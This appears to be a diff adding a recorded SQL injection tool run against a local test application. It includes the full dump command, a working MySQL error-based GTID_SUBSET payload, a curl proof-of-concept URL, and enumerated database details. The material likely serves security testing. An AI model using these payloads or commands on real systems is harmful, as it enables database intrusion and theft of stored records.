@@ -1,0 +1,27 @@
+$ sqlex -u 'http://127.0.0.1:8000/mysql/error?id=1' -t E -b --flush-session --banner --current-user --current-db --dbs -D shop -T users --dump
+
+[INFO] testing 'GET' parameter 'id'
+[INFO] heuristic detected possible DBMS: MySQL
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: error-based
+  Title    : MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+  Payload  :  AND GTID_SUBSET(CONCAT_WS(0x28,0x496e6a65637465647e,0x72306f746833783439,0x7e454e44),1337)-- wXyW
+  Evidence : DBMS error message reflected the injected expression's result in the response body
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/error?id=1%20AND%20GTID_SUBSET%28CONCAT_WS%280x28%2C0x496e6a65637465647e%2C0x72306f746833783439%2C0x7e454e44%29%2C1337%29--%20wXyW'
+
+[INFO] banner: '8.4.11('
+[INFO] current user: 'root@%('
+[INFO] current database: 'shop('
+[INFO] available databases:
+  [1] mysql(
+  [2] information_schema(
+  [3] performance_schema(
+  [4] sys(
+  [5] shop(
+  [6] legacy_hr(
+
+[STATS] 83 requests in 1.4s
+
+[exit=0] [wall=1.4s]
